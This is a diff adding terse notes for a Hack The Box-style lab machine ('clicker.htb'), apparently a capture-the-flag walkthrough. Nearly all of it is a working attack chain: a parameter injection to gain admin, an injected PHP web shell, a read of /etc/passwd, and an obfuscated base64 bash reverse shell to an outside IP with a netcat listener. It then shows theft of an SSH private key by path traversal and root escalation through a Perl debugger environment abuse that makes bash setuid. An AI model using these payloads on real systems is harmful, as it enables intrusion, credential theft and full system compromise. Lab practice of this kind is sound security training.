@@ -1,0 +1,25 @@
+clicker.htb
+
+GET /save_game.php?clicks=89&level=0&role%0a=Admin
+--> logout, login
+
+POST /export.php HTTP/1.1
+Host: clicker.htb
+User-Agent: Mozilla/5.0 (Windows NT 10.0; rv:102.0) Gecko/20100101 Firefox/102.0
+Referer: http://clicker.htb/admin.php?msg=Data%20has%20been%20saved%20in%20exports/top_players_4gwpl4q4.txt
+Content-Type: application/x-www-form-urlencoded
+Origin: http://clicker.htb
+Cookie: PHPSESSID=kodm06s4gign5qb40vb1i8h4sm
+threshold=1000000&extension=php
+
+GET /save_game.php?clicks=89&level=0&nickname=<%3fphp+system($_GET['cmd'])+%3f>
+
+http://clicker.htb/exports/top_players_pe6hf3q2.php?cmd='command'
+etc/passwd --> user:jack
+Payload: 
+echo%20%22ZWNobyAic2ggLWkgPiYgL2Rldi90Y3AvMTAuMTAuMTQuMTM3LzQ1NTQgMD4mMSI=%22%20|%20base64%20-d%20|%20bash
+$ nc -lvnp 4554
+jack$ ./execute_query 5 ../.ssh/id_rsa
+$ ssh -i id_rsa jack@clicker.htb
+jack$ sudo PERL5OPT=-d PERL5DB='exec "chmod u+s /bin/bash"' /opt/monitor.sh
+jack$ bash -p
